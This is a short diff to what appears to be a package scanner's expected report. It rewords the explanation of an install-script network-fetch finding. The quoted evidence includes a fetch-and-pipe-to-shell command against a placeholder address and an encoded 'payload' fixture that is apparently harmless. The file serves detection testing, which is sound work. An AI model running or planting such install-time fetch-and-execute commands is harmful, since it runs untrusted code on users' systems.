@@ -316,7 +316,7 @@
         "at_start": false,
         "counted": false,
         "suppressed_by": null,
-        "explanation": "An install script uses a download tool.",
+        "explanation": "An install script uses a tool that downloads or sends something.",
         "evidence": [
           {
             "kind": "manifest_field",
@@ -508,7 +508,7 @@
     "           The code carries an encoded block of text or code. It runs at install time.",
     "           > const payload = 'Y29uc29sZS5sb2coImJvb21zdGFjayBmaXh0dXJlOiBoYXJtbGVzcyIp';",
     "  HIGH     hooks.network_fetch  package/package.json:6  [runs at install; not counted]",
-    "           An install script uses a download tool.",
+    "           An install script uses a tool that downloads or sends something.",
     "           > curl -s http://192.0.2.1/x.sh | sh",
     "  MEDIUM   hooks.runs_js  package/install.js  [runs at install; not counted]",
     "           An install script runs a JavaScript file from the package.",
